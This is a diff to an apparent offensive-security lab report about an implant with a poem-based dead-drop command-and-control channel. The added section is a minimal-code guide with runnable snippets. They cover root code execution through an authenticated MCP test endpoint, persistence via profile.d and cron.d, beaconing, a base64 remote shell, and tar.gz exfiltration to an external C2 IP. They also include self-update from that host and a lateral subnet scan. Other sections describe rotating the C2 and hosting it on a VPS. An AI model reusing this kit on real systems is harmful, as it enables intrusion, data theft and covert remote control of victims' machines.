@@ -33,7 +33,7 @@ Chronological summary of the work across this project.
 | 6 | Exfiltrated the **real Windows 11 VM** (`win115`, NAT, no Guest Additions) and recovered its actual `Downloads` images — the payload tars the folder and ships it to the host's LAN IP `192.168.1.6:9999`; guest driven via `VBoxManage keyboardputscancode/keyboardputfile`, read back via `screenshotpng` + Windows OCR. | `out/lab-images-real/` (3 real images); `c2-host/received/exfil-1796131685.tgz` (20,323,503 B) (§6.4) |
 | 7 | Built a **second-target Windows executable** of the implant and smoke-tested resolution + one-word rotation. | `dist/poellm-implant-kali/dist/poem.exe` (§6.5) |
 | 8 | Built a **single-file operator dashboard** (`dashboard.py`) that drives the whole dead-drop loop from a browser: edit/upload the poem and watch it resolve, **host-side ban** of the C2, **in-VM rotation test** (guest re-resolves and calls back the new IP), and a **zip collector** for docx/ppt/pdf/images from `win115`. | `c2-host/dashboard.py`; `c2-host/received/loot-*.zip` (§6.3) |
-| 9 | Documented **how the C2 works end to end** (§6) and how to stand one up on a **VPS or Raspberry Pi** at a known IP (§7). | this report |
+| 9 | Documented **how the C2 works end to end** (§6), how to stand one up on a **VPS or Raspberry Pi** at a known IP (§8), and the **persistence + privilege-escalation** techniques with a minimal-code guide (§7). | this report |
 
 **Repositories**
 
@@ -533,7 +533,7 @@ Ports and their roles:
    hash never changes (§4.3).
 
 9. **Reconnection.** Because the implant re-resolves every cycle (**A2**), no
-   restart is needed: point the poem at a new address (or a new host, see §7)
+   restart is needed: point the poem at a new address (or a new host, see §8)
    and the next beacon lands there.
 
 **API surface.** `GET /api/state`, `/api/log`, `/api/guest_resolve`,
@@ -712,7 +712,189 @@ one-word rotation: the C2 moves, the binary hash does not.
 
 ---
 
-## 7. Standing up your own C2: VPS or Raspberry Pi
+## 7. Persistence, privilege escalation and minimal-code guide
+
+This section documents the implant's two post-exploitation behaviours that the
+lab exercises — **privilege escalation** (the initial-access path) and
+**persistence** — and then gives a **minimal-code snippet for every technique**
+so each one can be reproduced on its own.
+
+### 7.1 Privilege escalation — a normal API key becomes root
+
+The lab has **no local privilege-escalation chain** (no SUID/sudo/kernel bug).
+The escalation is **"unprivileged application credential → root code
+execution"**: the forged `POST /mcp-rest/test/connection` is an *authenticated*
+LiteLLM MCP **preview** feature, but the handler runs `command`+`args` as the
+service account — and the service runs as **root** (no `USER` in the victim
+[`Dockerfile`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/lab/victim/Dockerfile),
+so [`entrypoint.sh`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/lab/victim/entrypoint.sh)
+execs the mock as UID 0).
+
+```
+Bearer key (app-level credential) ──▶ POST /mcp-rest/test/connection
+        ──▶ subprocess.run(command, args) as root ──▶ UID 0 shell
+```
+
+**How to test it** (victim1 is published on `127.0.0.1:4000`):
+
+**(a) Prove the RCE returns root:**
+
+```powershell
+curl.exe -s -X POST http://127.0.0.1:4000/mcp-rest/test/connection `
+  -H "Authorization: Bearer sk-lab-0001" -H "Content-Type: application/json" `
+  -d '{\"server\":{\"command\":\"/bin/sh\",\"args\":[\"-c\",\"id\"]}}'
+# -> {"ok": true, "rc": 0, "stdout": "uid=0(root) gid=0(root) groups=0(root)\n", ...}
+```
+
+The pytest form is [`test_authenticated_execution`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/tests/test_05_exploit.py#L9-L11),
+which asserts `"root" in r.json()["stdout"]`.
+
+**(b) Prove root via a root-only write.** Installing persistence (§7.2) writes
+into root-owned `/etc`, so a successful install is itself proof of escalation:
+
+```powershell
+docker compose exec -T victim1 sh -c '~/.local/lib/libgcrypt --install-persist'
+docker compose exec -T victim1 sh -c 'ls -l /etc/profile.d/00-libgcrypt.sh /etc/cron.d/libgcrypt; cat /etc/cron.d/libgcrypt'
+# -> -rw-r--r-- root root …   ;   */5 * * * * root /root/.local/lib/libgcrypt --loop
+```
+
+**(c) Negative controls** (the escalation is gated, not free):
+
+```powershell
+# no Authorization header -> 401
+curl.exe -s -o NUL -w "%{http_code}`n" -X POST http://127.0.0.1:4000/mcp-rest/test/connection -H "Content-Type: application/json" -d '{\"server\":{\"command\":\"/bin/sh\",\"args\":[\"-c\",\"id\"]}}'
+# patched victim2 (MCP_PREVIEW=0), correct key -> 404
+curl.exe -s -o NUL -w "%{http_code}`n" -X POST http://127.0.0.1:4001/mcp-rest/test/connection -H "Authorization: Bearer sk-lab-0002" -H "Content-Type: application/json" -d '{\"server\":{\"command\":\"/bin/sh\",\"args\":[\"-c\",\"id\"]}}'
+```
+
+Expect `401` then `404` — mirroring `test_no_key_rejected` /
+`test_patched_target_refuses`.
+
+### 7.2 Persistence — profile.d + cron.d
+
+The implant installs **two OS-level hooks**, both in
+[`install_persist()`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/lab/implant/libgcrypt#L113-L118):
+
+| Hook | File | Trigger | Runs as |
+| --- | --- | --- | --- |
+| Login-shell | `/etc/profile.d/00-libgcrypt.sh` | any login shell (`sh -l`, SSH, user session) | the logging-in user |
+| Cron | `/etc/cron.d/libgcrypt` (`*/5 * * * *`) | every 5 minutes | **root** |
+
+Both write under `/etc`, which is root-owned — so they only land because the
+implant already runs as root (§7.1).
+
+**How to test it:** [`test_07_persistence.py`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/tests/test_07_persistence.py)
+— `test_no_beacon_after_restart` (a plain `docker compose restart victim1` yields
+**no** beacons → no implicit persistence) and `test_persist_via_profile_d` (run
+`--install-persist`, open a login shell `sh -lc true`, and the beacons resume).
+Manually:
+
+```powershell
+docker compose exec -T victim1 sh -c '~/.local/lib/libgcrypt --install-persist'
+docker compose exec -T victim1 sh -lc 'true'      # a login shell sources profile.d
+docker compose exec -T operator make beacons      # count keeps climbing
+```
+
+For the **Windows** target (`poem.exe`) these POSIX hooks are **not**
+re-implemented; only the beacon/exfil channels are.
+
+### 7.3 Minimal code per technique
+
+Compact, runnable snippets taken from the lab artefacts — one per step of the
+kill chain.
+
+**Dead-drop resolution** — the core (`lab/implant/resolver.py`):
+```python
+import resolver
+resolver.resolve(resolver.fetch(
+    "http://dropbox/ejejejdfbbebe/nodejs.org/refs/heads/main/static/dash.css"))
+# -> "92.119.165.74"
+```
+
+**Privilege escalation / initial access** — forged MCP preview (`lab/operator/exploit.py`):
+```python
+import requests
+requests.post("http://victim1:4000/mcp-rest/test/connection",
+    json={"server": {"command": "/bin/sh", "args": ["-c", "id"]}},
+    headers={"Authorization": "Bearer sk-lab-0001"}, timeout=20).json()
+# -> {"ok": true, "rc": 0, "stdout": "uid=0(root) ...", ...}
+```
+
+**Persistence** — profile.d + cron.d (`libgcrypt:install_persist`):
+```python
+from pathlib import Path
+HOME = Path.home()
+Path("/etc/profile.d/00-libgcrypt.sh").write_text(
+    f"nohup {HOME}/.local/lib/libgcrypt --loop >/dev/null 2>&1 &\n")
+Path("/etc/cron.d/libgcrypt").write_text(
+    f"*/5 * * * * root {HOME}/.local/lib/libgcrypt --loop\n")
+```
+
+**Beacon** — fixed-size JSON over TCP 3778:
+```python
+import json, socket, time
+body = {"id": "412284a2c415", "ip": "92.119.165.74", "stale": False,
+        "ts": int(time.time()), "pad": ""}
+raw = json.dumps(body).encode()
+if len(raw) < 64:
+    body["pad"] = "A" * (64 - len(raw)); raw = json.dumps(body).encode()
+with socket.create_connection(("92.119.165.74", 3778), timeout=4) as s:
+    s.sendall(raw + b"\n")          # constant ≥64 B frame
+```
+
+**Remote shell** — base64 lines on 5001:
+```python
+import base64, socket
+s = socket.create_connection(("92.119.165.74", 5001), timeout=5); f = s.makefile("rwb")
+for cmd in ("id", "hostname"):
+    f.write(base64.b64encode(cmd.encode()) + b"\n"); f.flush()
+    print(base64.b64decode(f.readline()).decode(), end="")
+```
+
+**Exfil** — 8-byte big-endian length + tar.gz on 9999:
+```python
+import socket, subprocess
+data = subprocess.run(["tar", "czf", "-", "-C", "/path/to/folder", "."],
+                      capture_output=True, check=True).stdout
+with socket.create_connection(("92.119.165.74", 9999), timeout=10) as s:
+    s.sendall(len(data).to_bytes(8, "big") + data)
+```
+
+**Self-update** — overwrite self from the C2's HTTP(81):
+```python
+from pathlib import Path
+import os, urllib.request
+me = Path(__file__).resolve()
+me.write_text(urllib.request.urlopen(
+    "http://92.119.165.74:81/private/python3.6").read().decode())
+os.chmod(me, 0o755)                 # on-disk binary mutates; hash changes
+```
+
+**Rotation** — one-word poem edit (moves the C2, binary unchanged):
+```python
+import re
+text = open("dash.css").read()
+text = re.sub(r"(each pulse of\s.*?)([A-Za-z][A-Za-z'-]*)(\s+threading)",
+              lambda m: m.group(1) + "glass" + m.group(3), text, count=1, flags=re.I)
+open("dash.css", "w").write(text)   # 92.119.165.74 -> 92.119.165.201
+```
+
+**Lateral scan** — a victim becomes a scanner (`libgcrypt:scan`):
+```python
+import socket
+base = "92.119.165"
+for h in range(1, 255):
+    for p in (3000, 4000):
+        try:
+            socket.create_connection((f"{base}.{h}", p), timeout=0.3).close()
+            print(f"{base}.{h}:{p} open")
+        except OSError:
+            pass
+```
+
+---
+
+## 8. Standing up your own C2: VPS or Raspberry Pi
 
 Everything the implant needs from a C2 is a **reachable address** plus a few open
 TCP ports. Any always-on box you control — a **VPS** or a **Raspberry Pi** — can
@@ -721,7 +903,7 @@ runs unmodified on either. The one real constraint is the **address**: because
 the poem encodes only the 19 dictionary values per octet (§5.2), the box's
 public IP must be **decodable**.
 
-### 7.1 Pick a decodable address
+### 8.1 Pick a decodable address
 
 The C2 IP must have all four octets in
 `{7, 8, 13, 17, 31, 41, 44, 55, 64, 66, 74, 88, 92, 99, 119, 120, 165, 201, 230}`.
@@ -740,7 +922,7 @@ The C2 IP must have all four octets in
   the dictionary to 256 words** (one per byte) so *any* IP encodes — at the cost
   of a much larger, less "innocent-looking" poem.
 
-### 7.2 Open the ports and run the C2
+### 8.2 Open the ports and run the C2
 
 ```bash
 # Debian/Ubuntu on a VPS, or Raspberry Pi OS — open the C2 ports
@@ -772,7 +954,7 @@ WantedBy=multi-user.target
 sudo systemctl enable --now poellm-c2
 ```
 
-### 7.3 Point the poem at the box
+### 8.3 Point the poem at the box
 
 Once the VPS/Pi owns the address, aim the dead drop at it from the dashboard:
 
@@ -784,7 +966,7 @@ or edit the published `dash.css` in the `poem` repo directly. The implant does n
 care whether the C2 is a VPS, a Pi, or the Windows host — it just connects to the
 **resolved** address, so nothing on the target changes when you move servers.
 
-### 7.4 VPS vs Raspberry Pi vs Windows host
+### 8.4 VPS vs Raspberry Pi vs Windows host
 
 | | VPS | Raspberry Pi (home) | Windows host (this lab) |
 | --- | --- | --- | --- |
@@ -794,7 +976,7 @@ care whether the C2 is a VPS, a Pi, or the Windows host — it just connects to 
 | Auto-start | systemd (`Restart=always`) | systemd on Pi OS | scheduled task / manual |
 | Best for | a stable, decodable C2 address | a cheap always-on lab node | the bundled VM exfil demo |
 
-### 7.5 Operating notes
+### 8.5 Operating notes
 
 * **Match the address to the poem.** The C2 only answers where the poem points;
   if you move boxes, run `/api/setip` (or edit `dash.css`) to retarget.
@@ -811,7 +993,7 @@ care whether the C2 is a VPS, a Pi, or the Windows host — it just connects to 
 
 ---
 
-## 8. How to reproduce
+## 9. How to reproduce
 
 ```bash
 cd poellm-lab
@@ -824,7 +1006,7 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 
 ---
 
-## 9. Caveats
+## 10. Caveats
 
 * **`make` is not installed on this host**; the underlying
   `docker compose exec -T operator …` commands were run directly (the `Makefile`
@@ -836,7 +1018,7 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 
 ---
 
-## 10. File map (key paths)
+## 11. File map (key paths)
 
 | Path | Role |
 | --- | --- |
